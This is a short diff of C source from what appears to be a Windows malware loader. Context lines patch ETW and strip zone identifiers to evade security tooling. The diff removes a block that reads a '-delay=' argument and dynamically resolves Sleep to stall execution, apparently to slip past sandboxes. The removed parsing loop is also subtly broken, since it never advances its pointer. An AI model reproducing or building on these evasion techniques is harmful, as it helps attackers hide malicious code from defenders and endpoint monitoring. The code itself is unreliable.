@@ -875,17 +875,6 @@ void entry() {
     if (hProv = gen_context()) {
         _strip_zone();
         _patch_etw();
-    { const WCHAR* q = GetCommandLineW();
-      while (q && *q) {
-        if (q[0]==L'-' && q[1]==L'd' && q[2]==L'e' && q[3]==L'l' && q[4]==L'a' && q[5]==L'y' && q[6]==L'=') {
-          int ds = 0; const WCHAR* dq = q + 7;
-          while (*dq >= L'0' && *dq <= L'9') ds = ds * 10 + (*dq - L'0');
-          if (ds > 0) { typedef VOID (WINAPI *SLP)(DWORD); SLP slp = (SLP)GetProcAddress(GetModuleHandleW(L"kernel32.dll"), "Sleep"); if (slp) slp((DWORD)ds * 1000); }
-          break;
-        }
-        q++;
-      }
-    }
         /* hdr wipe disabled */
         int argc = 0;
         LPWSTR* argv = CommandLineToArgvW(GetCommandLineW(), &argc);
